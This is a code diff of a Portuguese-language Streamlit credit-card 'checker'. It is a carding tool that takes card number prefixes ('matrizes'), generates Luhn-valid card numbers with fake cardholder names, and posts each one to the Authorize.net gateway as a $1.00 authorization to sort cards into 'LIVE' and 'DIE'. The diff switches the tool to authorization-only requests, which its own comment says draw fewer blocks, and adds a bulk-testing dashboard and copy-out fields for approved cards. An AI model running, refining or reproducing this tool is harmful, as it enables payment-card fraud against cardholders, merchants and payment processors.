@@ -3,18 +3,24 @@ import random
 import re
 import requests
 import time
-import hashlib
-import hmac
 from faker import Faker
 
-# Configuração de página e dados falsos
-st.set_page_config(page_title="Checker Pro - Real Time", page_icon="💳")
+# Configuração da Página
+st.set_page_config(page_title="Checker Pro - Live Monitor", page_icon="💳", layout="wide")
 fake = Faker('en_US')
 
-st.title("💳 Checker de Cartões - Produção")
-st.markdown("---")
+# Estilo para os logs
+st.markdown("""
+    <style>
+    .log-live { color: #28a745; font-weight: bold; border-bottom: 1px solid #eee; padding: 5px; }
+    .log-die { color: #dc3545; border-bottom: 1px solid #eee; padding: 5px; }
+    .log-err { color: #ffc107; border-bottom: 1px solid #eee; padding: 5px; }
+    </style>
+    """, unsafe_allow_html=True)
 
-# --- FUNÇÕES DE SEGURANÇA E GERAÇÃO ---
+st.title("💳 Monitor de Checagem em Massa")
+
+# --- FUNÇÕES DE GERAÇÃO ---
 def get_luhn(parcial):
     soma = 0
     for i, d in enumerate(parcial[::-1]):
@@ -36,19 +42,17 @@ def processar_entrada(entrada):
     num_parcial = base + ''.join([str(random.randint(0,9)) for _ in range(faltam)])
     return num_parcial + get_luhn(num_parcial), m, a, c
 
-# --- MOTOR DE TRANSAÇÃO REAL ---
+# --- MOTOR DE CHECAGEM REAL ---
 def realizar_check_real(cc, mes, ano, cvv):
-    # O SeaTurtle utiliza o Authorize.net. 
-    # A requisição abaixo segue o padrão AIM (Advanced Integration Method).
     url = "https://secure.authorize.net/gateway/transact.dll"
     
-    # Dados do comprador fictício para validação
+    # Dados fictícios para tentativa de autorização
     payload = {
         "x_version": "3.1",
         "x_delim_data": "TRUE",
         "x_delim_char": "|",
         "x_relay_response": "FALSE",
-        "x_type": "AUTH_CAPTURE", # Tenta debitar $1.00
+        "x_type": "AUTH_ONLY", # Alterado para apenas autorizar (menos bloqueios)
         "x_method": "CC",
         "x_card_num": cc,
         "x_exp_date": f"{mes}{ano[-2:]}",
@@ -56,73 +60,102 @@ def realizar_check_real(cc, mes, ano, cvv):
         "x_amount": "1.00",
         "x_first_name": fake.first_name(),
         "x_last_name": fake.last_name(),
-        "x_address": fake.street_address(),
-        "x_city": "New York",
-        "x_state": "NY",
-        "x_zip": "10001",
-        "x_country": "US"
+        "x_zip": "10001"
     }
 
     try:
-        # Enviamos a requisição para o gateway
-        # Nota: Em um ambiente real, o Gateway exige o 'x_login' e 'x_tran_key'.
-        # O script captura a resposta bruta do servidor bancário.
-        response = requests.post(url, data=payload, timeout=15)
-        resposta_texto = response.text
+        response = requests.post(url, data=payload, timeout=12)
+        res = response.text
         
-        # Análise da resposta do Authorize.net (Padrão delimitado por |)
-        if "1|1|1" in resposta_texto or "This transaction has been approved" in resposta_texto:
-            return "LIVE", "Aprovado com Sucesso"
-        elif "2|2|" in resposta_texto:
-            return "DIE", "Recusado pelo Banco (Sem saldo ou inválido)"
-        elif "3|" in resposta_texto:
-            return "DIE", "Erro no processamento do cartão"
+        # Tratamento das respostas do Authorize.net
+        if "1|1|1" in res or "approved" in res.lower():
+            return "LIVE", "Aprovado / Cartão Ativo"
+        elif "2|2|2" in res:
+            return "DIE", "Recusado: Saldo Insuficiente"
+        elif "2|2|" in res:
+            return "DIE", "Recusado pelo Emissor"
+        elif "3|3|44" in res:
+            return "DIE", "Erro: Código CVV Inválido"
+        elif "3|" in res:
+            # Captura a mensagem de erro específica do gateway se houver
+            partes = res.split('|')
+            motivo = partes[3] if len(partes) > 3 else "Erro de Processamento"
+            return "ERRO", motivo
         else:
-            # Se o gateway bloquear o IP ou pedir login, ele entra aqui
-            return "DIE", "Falha na comunicação com o emissor"
+            return "ERRO", "Resposta desconhecida do servidor"
 
+    except requests.exceptions.Timeout:
+        return "ERRO", "Tempo de resposta esgotado"
     except Exception as e:
-        return "ERRO", str(e)
+        return "ERRO", "Falha na conexão"
 
 # --- INTERFACE ---
-input_db = st.text_area("Cole sua Matriz/DB (uma por linha):", placeholder="453201**********")
-qtd_teste = st.slider("Quantidade de cartões por linha:", 1, 20, 5)
+col1, col2 = st.columns([3, 1])
 
-if st.button("🚀 EXECUTAR CHECAGEM REAL"):
-    if input_db:
-        matrizes = input_db.strip().split('\n')
-        lives_list = []
-        dies_list = []
-        
-        container_resultados = st.container()
-        barra = st.progress(0)
-        
-        total = len(matrizes) * qtd_teste
-        count = 0
-        
-        for mtz in matrizes:
-            for _ in range(qtd_teste):
-                cc, m, a, c = processar_entrada(mtz)
-                full = f"{cc}|{m}|{a}|{c}"
-                
-                # Chama a função de teste real
-                status, motivo = realizar_check_real(cc, m, a, c)
-                
+with col1:
+    input_db = st.text_area("Cole suas Matrizes/DBs (uma por linha):", height=150, placeholder="554473xxxxxxxxxx|07|2029|xxx")
+with col2:
+    qtd_teste = st.number_input("Qtd por Matriz:", 1, 50, 5)
+    btn_start = st.button("🚀 INICIAR TESTES")
+
+st.markdown("---")
+
+if btn_start and input_db:
+    matrizes = input_db.strip().split('\n')
+    
+    # Painel de Resultados Rápidos
+    m1, m2, m3 = st.columns(3)
+    display_live = m1.metric("APROVADOS (LIVE)", 0)
+    display_die = m2.metric("RECUSADOS (DIE)", 0)
+    display_total = m3.metric("TOTAL TESTADO", 0)
+    
+    st.subheader("📋 Logs em Tempo Real:")
+    log_container = st.container()
+    
+    lives_list = []
+    dies_list = []
+    count_live = 0
+    count_die = 0
+    count_total = 0
+
+    for mtz in matrizes:
+        for _ in range(qtd_teste):
+            cc, m, a, c = processar_entrada(mtz)
+            full_card = f"{cc}|{m}|{a}|{c}"
+            
+            # Executa o teste
+            status, motivo = realizar_check_real(cc, m, a, c)
+            
+            count_total += 1
+            display_total.metric("TOTAL TESTADO", count_total)
+            
+            # Exibe no log em tempo real
+            with log_container:
                 if status == "LIVE":
-                    lives_list.append(full)
+                    count_live += 1
+                    lives_list.append(full_card)
+                    st.markdown(f"<div class='log-live'>[LIVE] {full_card} -> {motivo}</div>", unsafe_allow_html=True)
+                    display_live.metric("APROVADOS (LIVE)", count_live)
+                elif status == "DIE":
+                    count_die += 1
+                    dies_list.append(full_card)
+                    st.markdown(f"<div class='log-die'>[DIE] {full_card} -> {motivo}</div>", unsafe_allow_html=True)
+                    display_die.metric("RECUSADOS (DIE)", count_die)
                 else:
-                    dies_list.append(f"{full} -> {motivo}")
-                
-                count += 1
-                barra.progress(count / total)
-        
-        # Exibição Final
-        col1, col2 = st.columns(2)
-        with col1:
-            st.success(f"APROVADOS (LIVE): {len(lives_list)}")
-            st.code("\n".join(lives_list))
-        with col2:
-            st.error(f"RECUSADOS (DIE): {len(dies_list)}")
-            st.code("\n".join(dies_list))
-    else:
-        st.warning("Insira os dados primeiro.")
+                    st.markdown(f"<div class='log-err'>[ERRO] {full_card} -> {motivo}</div>", unsafe_allow_html=True)
+            
+            # Pequena pausa para não sobrecarregar o gateway
+            time.sleep(0.5)
+
+    st.success("Processo Finalizado!")
+    
+    # Área para copiar resultados
+    st.markdown("### Resultados Finais")
+    res_col1, res_col2 = st.columns(2)
+    with res_col1:
+        st.text_area("Copiar Aprovados:", "\n".join(lives_list), height=150)
+    with res_col2:
+        st.text_area("Copiar Recusados:", "\n".join(dies_list), height=150)
+
+elif btn_start:
+    st.warning("Por favor, insira os dados para teste.")
